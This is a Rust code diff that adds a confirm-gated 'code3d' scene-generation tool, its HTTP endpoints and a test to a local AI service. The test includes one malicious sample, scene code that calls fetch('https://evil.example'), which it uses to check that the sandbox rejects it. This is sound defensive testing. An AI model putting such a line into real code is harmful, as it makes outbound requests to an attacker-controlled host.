@@ -343,6 +343,7 @@ impl Shared {
             "retrieval" => "retrieval",
             "keimkern-core" => "keimkern-core",
             "craft-anything" => "craft-anything",
+            "code3d" => "code3d",
             _ => "orion-synthexis",
         };
         let mut attribution = crate::pseudo_everywhere::Attribution::pseudo(
@@ -3005,6 +3006,233 @@ fn craft_anything_tool_definition() -> Value {
     definition
 }
 
+
+// ---------------------------------------------------------------------------
+// Code-in-3D (crate::code3d): model writes scene code, deterministic
+// Rust sandbox interprets it, validated GLB/OBJ/STL export. fal.ai is
+// optional legacy only — never required, never the default.
+// ---------------------------------------------------------------------------
+
+fn code3d_availability(shared: &Shared) -> crate::code3d::ProviderAvailability {
+    use crate::escalation::ProviderKind;
+    let providers = &shared.escalation.providers;
+    #[cfg(not(target_os = "android"))]
+    let gguf_available = shared.gguf_model_path.is_some()
+        || shared.gguf_runtime.lock().map(|slot| slot.is_some()).unwrap_or(false);
+    #[cfg(target_os = "android")]
+    let gguf_available = false;
+    crate::code3d::ProviderAvailability {
+        gguf_available,
+        tier2_enabled: shared.escalation.enabled && !shared.public_api,
+        tier2_noauth_available: providers
+            .iter()
+            .any(|p| p.enabled && p.kind == ProviderKind::NoAuth),
+        tier2_byok_available: providers
+            .iter()
+            .any(|p| p.enabled && p.kind == ProviderKind::Byok),
+        openai_compatible_available: std::env::var("KEIMKERN_CODE3D_OPENAI_URL")
+            .map(|v| !v.trim().is_empty())
+            .unwrap_or(false),
+    }
+}
+
+fn code3d_mechanism(action: &str) -> String {
+    format!("code3d-{}", action.replace('_', "-"))
+}
+
+/// Transport contract: known action, args object, and explicit
+/// confirm=true for calls that can spend provider credits / load a
+/// model (generate) or write files / run an external tool (execute
+/// with output_dir/external_tool).
+fn validate_code3d_call(action: &str, args: &Value) -> Result<(), String> {
+    if !crate::code3d::ACTIONS.contains(&action) {
+        return Err(format!(
+            "unknown code3d action {action:?}; expected one of {}",
+            crate::code3d::ACTIONS.join(", ")
+        ));
+    }
+    if !args.is_object() {
+        return Err("code3d args must be a JSON object".to_string());
+    }
+    let mutating = action == "generate"
+        || (action == "execute"
+            && (args.get("output_dir").is_some() || args.get("external_tool").is_some()));
+    if mutating && args.get("confirm").and_then(Value::as_bool) != Some(true) {
+        return Err(format!(
+            "code3d action {action} requires explicit confirm=true in args \
+             (it may call a provider, write files, or run an allowlisted external tool)"
+        ));
+    }
+    Ok(())
+}
+
+fn parse_code3d_endpoint_body(body: &Value) -> Result<(String, Value), String> {
+    let object = body
+        .as_object()
+        .ok_or("code3d request body must be a JSON object")?;
+    for key in object.keys() {
+        if !matches!(key.as_str(), "action" | "args") {
+            return Err(format!(
+                "unknown code3d request field {key:?}; expected action and args"
+            ));
+        }
+    }
+    let action = object
+        .get("action")
+        .and_then(Value::as_str)
+        .filter(|action| !action.is_empty())
+        .ok_or("code3d request needs a string action")?
+        .to_string();
+    let args = object.get("args").cloned().unwrap_or_else(|| json!({}));
+    validate_code3d_call(&action, &args)?;
+    Ok((action, args))
+}
+
+fn parse_code3d_tool_args(args: &Value) -> Result<(String, Value), String> {
+    let object = args
+        .as_object()
+        .ok_or("code3d tool arguments must be a JSON object")?;
+    let action = object
+        .get("action")
+        .and_then(Value::as_str)
+        .filter(|action| !action.is_empty())
+        .ok_or("code3d tool arguments need a string action")?
+        .to_string();
+    let mut inner = if let Some(nested) = object.get("args") {
+        for key in object.keys() {
+            if !matches!(key.as_str(), "action" | "args" | "confirm") {
+                return Err(format!(
+                    "code3d tool argument {key:?} must be inside args, not beside it"
+                ));
+            }
+        }
+        nested.clone()
+    } else {
+        let mut flat = object.clone();
+        flat.remove("action");
+        Value::Object(flat)
+    };
+    if let Some(confirm) = object.get("confirm") {
+        if let Some(inner_object) = inner.as_object_mut() {
+            inner_object.insert("confirm".to_string(), confirm.clone());
+        }
+    }
+    validate_code3d_call(&action, &inner)?;
+    Ok((action, inner))
+}
+
+fn dispatch_code3d(
+    shared: &Shared,
+    action: &str,
+    args: &Value,
+) -> Result<(Value, &'static str, String), String> {
+    validate_code3d_call(action, args)?;
+    let availability = code3d_availability(shared);
+    let escalation = shared.escalation.clone();
+    let resolve = |kind: crate::code3d::ProviderKind3d,
+                   language: crate::code3d::SceneLanguage|
+     -> Result<Box<dyn crate::code3d::SceneCodeProvider>, String> {
+        use crate::code3d::ProviderKind3d;
+        use crate::escalation::ProviderKind;
+        match kind {
+            ProviderKind3d::Pseudo => Ok(Box::new(crate::code3d::PseudoSceneProvider {
+                language,
+            })),
+            ProviderKind3d::LocalGguf => {
+                #[cfg(not(target_os = "android"))]
+                {
+                    let runtime = ensure_gguf_runtime(shared)?;
+                    let label = shared
+                        .gguf_model_path
+                        .as_deref()
+                        .and_then(|path| {
+                            std::path::Path::new(path)
+                                .file_name()
+                                .map(|n| n.to_string_lossy().into_owned())
+                        })
+                        .unwrap_or_else(|| "local-gguf".to_string());
+                    Ok(Box::new(crate::code3d::GgufSceneProvider {
+                        runtime,
+                        model_label: label,
+                    }))
+                }
+                #[cfg(target_os = "android")]
+                {
+                    let _ = language;
+                    Err("local GGUF code3d provider is unavailable on Android".to_string())
+                }
+            }
+            ProviderKind3d::Tier2NoAuth
+            | ProviderKind3d::Tier2Byok
+            | ProviderKind3d::OpenAiCompatible => {
+                // Dedicated OpenAI-compatible endpoint from env wins for
+                // the openai-compatible kind; otherwise the first
+                // matching Tier 2 provider. Keys stay in env vars.
+                let config = if kind == ProviderKind3d::OpenAiCompatible {
+                    match std::env::var("KEIMKERN_CODE3D_OPENAI_URL") {
+                        Ok(url) if !url.trim().is_empty() => {
+                            let key_env =
+                                std::env::var("KEIMKERN_CODE3D_OPENAI_KEY_ENV").ok();
+                            Some(crate::escalation::ProviderConfig {
+                                name: "code3d-openai-compatible".to_string(),
+                                kind: if key_env.is_some() {
+                                    ProviderKind::Byok
+                                } else {
+                                    ProviderKind::NoAuth
+                                },
+                                base_url: url,
+                                model: std::env::var("KEIMKERN_CODE3D_OPENAI_MODEL")
+                                    .unwrap_or_else(|_| "openai".to_string()),
+                                api_key_env: key_env,
+                                enabled: true,
+                            })
+                        }
+                        _ => None,
+                    }
+                } else {
+                    None
+                };
+                let config = match config {
+                    Some(config) => config,
+                    None => escalation
+                        .providers
+                        .iter()
+                        .find(|p| {
+                            p.enabled
+                                && match kind {
+                                    ProviderKind3d::Tier2NoAuth => {
+                                        p.kind == ProviderKind::NoAuth
+                                    }
+                                    ProviderKind3d::Tier2Byok => {
+                                        p.kind == ProviderKind::Byok
+                                    }
+                                    _ => true,
+                                }
+                        })
+                        .cloned()
+                        .ok_or_else(|| {
+                            format!("no configured provider for {}", kind.id())
+                        })?,
+                };
+                Ok(Box::new(crate::code3d::HttpSceneProvider {
+                    inner: crate::escalation::HttpProvider {
+                        config,
+                        timeout_secs: escalation.timeout_secs.max(30),
+                        max_tokens: escalation.max_tokens.clamp(4096, 8192),
+                    },
+                    kind,
+                }))
+            }
+            ProviderKind3d::Auto | ProviderKind3d::FalLegacy => Err(format!(
+                "provider {} must be resolved before dispatch",
+                kind.id()
+            )),
+        }
+    };
+    let result = crate::code3d::handle_action(action, args, &availability, &resolve)?;
+    Ok((result, "code3d", code3d_mechanism(action)))
+}
+
 /// Execute one Pseudo-AI recall locally (Tier 1 + shared Chimera
 /// brain bottleneck). `allow_private` gates private-memory
 /// mechanisms: Tier 2 passes the send_context opt-in (results go
@@ -3168,6 +3396,7 @@ fn tools_list() -> Value {
     ]});
     if let Some(data) = list.get_mut("data").and_then(Value::as_array_mut) {
         data.push(craft_anything_tool_definition());
+        data.push(crate::code3d::tool_definition());
         data.push(crate::pseudo_recall::tool_definition());
     }
     list
@@ -3243,6 +3472,10 @@ fn call_tool_raw(
     if name == "craft_anything" {
         let (action, inner) = parse_craft_anything_tool_args(args)?;
         return dispatch_craft_anything(&action, &inner);
+    }
+    if name == "code3d" {
+        let (action, inner) = parse_code3d_tool_args(args)?;
+        return dispatch_code3d(shared, &action, &inner);
     }
     validate_tool_arguments(name, args)?;
     let s = |k: &str| {
@@ -6223,6 +6456,11 @@ fn handle_conn(mut stream: TcpStream, shared: &Arc<Shared>) -> std::io::Result<(
                             .map(|action| craft_anything_mechanism(action))
                             .collect::<Vec<_>>(),
                          "note": "Craft Anything clean-room build harness via a user-installed sidecar (not bundled); engine catalog Unity/Unreal/Godot/Rust/STANBEYOND Spark with explicit confirm-gated Spark download (never auto-installed/run); mutating actions require confirm=true; unavailable on Android and on the public API profile"},
+                        {"tier": "code3d", "kind": "code-in-3d",
+                         "mechanisms": crate::code3d::ACTIONS.iter()
+                            .map(|action| code3d_mechanism(action))
+                            .collect::<Vec<_>>(),
+                         "note": "Code-in-3D: local GGUF / Pseudo-AI templates / Tier 2 No-Auth+BYOK / OpenAI-compatible model writes scene code (keim-scene/Three.js/Babylon/OpenSCAD/CadQuery/Blender Python/Spark Lua+Basic/glTF), deterministic Rust sandbox interprets it, validated GLB/OBJ/STL export with provenance; fal.ai optional legacy only, never required or default; generate/output/external actions require confirm=true; absent from the public API profile"},
                     ],
                     "pseudo_resident_bytes": shared.pseudo_bytes(),
                     "requests": requests, "expert_wakes": expert_wakes,
@@ -6274,6 +6512,63 @@ fn handle_conn(mut stream: TcpStream, shared: &Arc<Shared>) -> std::io::Result<(
                         200,
                         &json!({
                             "object": "orion_synthexis.craft_anything",
+                            "action": action, "result": result,
+                            "orion_synthexis": {
+                                "service": "orion-synthexis", "tier": tier,
+                                "mechanism": mechanism, "expert_wakes": 0,
+                                "resident_bytes": shared.pseudo_bytes(),
+                                "latency_us": t0.elapsed().as_micros() as u64,
+                            },
+                        }),
+                    )
+                }
+                Err(e) => error_json(&mut stream, 400, &e),
+            }
+        }
+        // Code-in-3D. Same private-profile inheritance as Craft
+        // Anything above; absent from the public/tunnel profile.
+        ("GET", "/v1/orion-synthexis/code3d") => {
+            let t0 = std::time::Instant::now();
+            let (result, tier, mechanism) =
+                match dispatch_code3d(shared, "status", &json!({})) {
+                    Ok(triple) => triple,
+                    Err(e) => return error_json(&mut stream, 400, &e),
+                };
+            shared.record(tier, 0);
+            write_json(
+                &mut stream,
+                200,
+                &json!({
+                    "object": "orion_synthexis.code3d",
+                    "action": "status",
+                    "result": result,
+                    "orion_synthexis": {
+                        "service": "orion-synthexis", "tier": tier,
+                        "mechanism": mechanism, "expert_wakes": 0,
+                        "resident_bytes": shared.pseudo_bytes(),
+                        "latency_us": t0.elapsed().as_micros() as u64,
+                    },
+                }),
+            )
+        }
+        ("POST", "/v1/orion-synthexis/code3d") => {
+            let body: Value = match serde_json::from_slice(&body_bytes) {
+                Ok(v) => v,
+                Err(e) => return error_json(&mut stream, 400, &format!("invalid JSON: {e}")),
+            };
+            let (action, args) = match parse_code3d_endpoint_body(&body) {
+                Ok(call) => call,
+                Err(e) => return error_json(&mut stream, 400, &e),
+            };
+            let t0 = std::time::Instant::now();
+            match dispatch_code3d(shared, &action, &args) {
+                Ok((result, tier, mechanism)) => {
+                    shared.record(tier, 0);
+                    write_json(
+                        &mut stream,
+                        200,
+                        &json!({
+                            "object": "orion_synthexis.code3d",
                             "action": action, "result": result,
                             "orion_synthexis": {
                                 "service": "orion-synthexis", "tier": tier,
@@ -7764,6 +8059,91 @@ mod tests {
             server.addr,
             "/v1/orion-synthexis/craft-anything",
             json!({"action": "status", "args": {}}),
+        );
+        assert!(hidden.contains("404 Not Found"), "{hidden}");
+        server.stop();
+    }
+
+    #[test]
+    fn code3d_endpoint_tool_confirm_gate_and_public_hidden() {
+        let server = pseudo_only_server(None, false);
+        let addr = server.addr;
+        let resp = http(
+            addr,
+            "GET /v1/orion-synthexis/code3d HTTP/1.1\r\nHost: 127.0.0.1\r\n\r\n",
+        );
+        assert!(resp.contains("200 OK"), "{resp}");
+        let body: Value =
+            serde_json::from_str(resp.split_once("\r\n\r\n").unwrap().1).expect("status JSON");
+        assert_eq!(body["object"], "orion_synthexis.code3d");
+        assert_eq!(body["orion_synthexis"]["tier"], "code3d");
+        assert_eq!(body["result"]["fal"]["required"], json!(false));
+        assert_eq!(body["result"]["fal"]["default"], json!(false));
+
+        // Generate without confirm is rejected before any provider runs.
+        let denied = post(
+            addr,
+            "/v1/orion-synthexis/code3d",
+            json!({"action": "generate", "args": {"prompt": "a chair"}}),
+        );
+        assert!(denied.contains("400 Bad Request"), "{denied}");
+        assert!(denied.contains("confirm=true"), "{denied}");
+
+        // Pseudo generate with confirm exports a GLB, no fal.
+        let resp = post(
+            addr,
+            "/v1/orion-synthexis/code3d",
+            json!({"action": "generate", "args": {
+                "confirm": true, "prompt": "a wooden chair",
+                "provider": "pseudo", "formats": ["glb", "obj", "stl"],
+            }}),
+        );
+        assert!(resp.contains("200 OK"), "{resp}");
+        let body: Value =
+            serde_json::from_str(resp.split_once("\r\n\r\n").unwrap().1).expect("generate JSON");
+        assert_eq!(body["result"]["fal_used"], json!(false));
+        assert_eq!(body["result"]["provider_kind"], "pseudo");
+        assert!(body["result"]["exports"]["glb"]["base64"].is_string());
+        assert!(body["result"]["stats"]["triangles"].as_u64().unwrap() > 0);
+        assert_eq!(body["result"]["validation"]["valid"], json!(true));
+
+        // Malicious scene code is rejected by the sandbox.
+        let denied = post(
+            addr,
+            "/v1/orion-synthexis/code3d",
+            json!({"action": "execute", "args": {
+                "language": "threejs",
+                "code": "fetch('https://evil.example'); const m = new THREE.Mesh(new THREE.BoxGeometry(1,1,1), new THREE.MeshStandardMaterial({color:0xff0000}));",
+            }}),
+        );
+        assert!(denied.contains("400 Bad Request"), "{denied}");
+        assert!(denied.contains("rejected"), "{denied}");
+
+        // Tool surface + listings.
+        let resp = post(
+            addr,
+            "/v1/orion-synthexis/tools/call",
+            json!({"tool": "code3d", "arguments": {"action": "status"}}),
+        );
+        assert!(resp.contains("200 OK"), "{resp}");
+        assert!(resp.contains("\"tier\":\"code3d\""), "{resp}");
+        let tools = http(
+            addr,
+            "GET /v1/orion-synthexis/tools HTTP/1.1\r\nHost: 127.0.0.1\r\n\r\n",
+        );
+        assert!(tools.contains("\"code3d\""), "{tools}");
+        let tiers = http(
+            addr,
+            "GET /v1/orion-synthexis/tiers HTTP/1.1\r\nHost: 127.0.0.1\r\n\r\n",
+        );
+        assert!(tiers.contains("\"tier\":\"code3d\""), "{tiers}");
+        server.stop();
+
+        // Public profile never exposes code3d.
+        let server = pseudo_only_server(None, true);
+        let hidden = http(
+            server.addr,
+            "GET /v1/orion-synthexis/code3d HTTP/1.1\r\nHost: 127.0.0.1\r\n\r\n",
         );
         assert!(hidden.contains("404 Not Found"), "{hidden}");
         server.stop();
